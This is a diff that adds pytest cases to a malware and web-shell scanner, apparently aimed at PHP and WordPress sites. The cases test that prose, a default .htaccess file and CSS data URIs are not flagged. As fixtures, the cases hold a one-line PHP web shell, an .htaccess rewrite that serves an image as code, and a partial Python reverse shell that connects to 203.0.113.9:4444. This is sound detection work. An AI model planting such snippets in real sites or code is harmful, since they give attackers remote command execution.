@@ -508,6 +508,132 @@ def test_commented_out_shell_call_does_not_score(make_tree, ruleset: RuleSet) ->
     assert scan(root, ruleset=ruleset, min_score=1).findings == []
 
 
+def test_prose_that_names_a_superglobal_stays_quiet(make_tree, ruleset: RuleSet) -> None:
+    """A note that writes ``$_GET['x']`` in a sentence is not a payload.
+
+    A readme, a changelog, or a security note in the tree names request
+    superglobals in prose. The ``shell.php_in_static_file`` rule matched the
+    superglobal alone, so ordinary text files reached medium with no PHP in
+    them. The pattern now needs a PHP open tag on the same line.
+    """
+    root = make_tree(
+        {
+            "readme.txt": (
+                "Security notes\n"
+                "Never pass $_GET['file'] straight to include().\n"
+                "A shell looks like eval($_POST['c']).\n"
+            )
+        }
+    )
+    assert scan(root, ruleset=ruleset, min_score=1).findings == []
+
+
+def test_a_superglobal_inside_a_php_tag_in_a_text_file_is_flagged(
+    make_tree, ruleset: RuleSet
+) -> None:
+    """A payload renamed ``.txt`` still carries an open tag before the read."""
+    root = make_tree({"notes.txt": "<?php system($_GET['c']); ?>\n"})
+    result = scan(root, ruleset=ruleset, min_score=1)
+    reasons = {reason.rule_id for finding in result.findings for reason in finding.reasons}
+    assert "shell.php_in_static_file" in reasons
+
+
+def test_default_wordpress_htaccess_is_not_a_hijack(make_tree, ruleset: RuleSet) -> None:
+    """The front-controller rewrite is the shape of a healthy WordPress site."""
+    root = make_tree(
+        {
+            ".htaccess": (
+                "# BEGIN WordPress\n"
+                "<IfModule mod_rewrite.c>\n"
+                "RewriteEngine On\n"
+                "RewriteRule ^index\\.php$ - [L]\n"
+                "RewriteCond %{REQUEST_FILENAME} !-f\n"
+                "RewriteRule . /index.php [L]\n"
+                "</IfModule>\n"
+            )
+        }
+    )
+    assert scan(root, ruleset=ruleset, min_score=1).findings == []
+
+
+def test_htaccess_rewrite_to_an_image_is_flagged(make_tree, ruleset: RuleSet) -> None:
+    """A rewrite that serves an image as code is still a hijack."""
+    root = make_tree({".htaccess": "RewriteEngine On\nRewriteRule . shell.jpg [L]\n"})
+    result = scan(root, ruleset=ruleset, min_score=1)
+    reasons = {reason.rule_id for finding in result.findings for reason in finding.reasons}
+    assert "shell.htaccess_rewrite_hijack" in reasons
+
+
+def test_inline_base64_asset_is_not_an_entropy_blob(make_tree, ruleset: RuleSet) -> None:
+    """A CSS sprite is base64 and high entropy, and is not a payload."""
+    import base64
+    import os
+
+    blob = base64.b64encode(os.urandom(900)).decode()
+    root = make_tree(
+        {
+            "assets/theme.css": (
+                ".icon{background:url(data:image/png;base64," + blob + ") no-repeat;}\n"
+            )
+        }
+    )
+    result = scan(root, ruleset=ruleset, min_score=1)
+    reasons = {reason.rule_id for finding in result.findings for reason in finding.reasons}
+    assert "heuristic.high_entropy_blob" not in reasons
+
+
+def test_a_plain_base64_blob_still_scores(make_tree, ruleset: RuleSet) -> None:
+    """Removing the data-URI case must not hide a real payload blob."""
+    import base64
+    import os
+
+    blob = base64.b64encode(os.urandom(900)).decode()
+    root = make_tree({"payload.php": "<?php\n$data = '" + blob + "';\n"})
+    result = scan(root, ruleset=ruleset, min_score=1)
+    reasons = {reason.rule_id for finding in result.findings for reason in finding.reasons}
+    assert "heuristic.high_entropy_blob" in reasons
+
+
+def test_python_socket_client_is_not_a_reverse_shell(make_tree, ruleset: RuleSet) -> None:
+    """A plain TCP client is not a backdoor."""
+    client = (
+        "import socket\n"
+        "s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n"
+        "s.connect((host, port))\n"
+    )
+    root = make_tree({"tools/netprobe.py": client})
+    reasons = {
+        reason.rule_id
+        for finding in scan(root, ruleset=ruleset, min_score=1).findings
+        for reason in finding.reasons
+    }
+    assert "shell.reverse_connect" not in reasons
+
+
+def test_python_reverse_shell_is_flagged(make_tree, ruleset: RuleSet) -> None:
+    """A socket that hands off to a shell is still a finding."""
+    backdoor = (
+        "import socket, os, subprocess\n"
+        "s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n"
+        "s.connect(('203.0.113.9', 4444))\n"
+        "os.dup2(s.fileno(), 0)\n"
+    )
+    root = make_tree({"tools/svc.py": backdoor})
+    reasons = {
+        reason.rule_id
+        for finding in scan(root, ruleset=ruleset, min_score=1).findings
+        for reason in finding.reasons
+    }
+    assert "shell.reverse_connect" in reasons
+
+
+def test_text_that_names_a_decoded_eval_stays_quiet(make_tree, ruleset: RuleSet) -> None:
+    """Release notes that quote a decoder call are prose."""
+    notes = "Release notes\n- a file that hides code in eval(base64_decode($x)) is found\n"
+    root = make_tree({"notes/CHANGELOG.txt": notes})
+    assert scan(root, ruleset=ruleset, min_score=1).findings == []
+
+
 def test_login_session_write_is_only_a_hint(make_tree, ruleset: RuleSet) -> None:
     """Every hand-written login form sets a session flag."""
     root = make_tree({"login.php": "<?php\n$_SESSION['logged'] = 1;\n"})
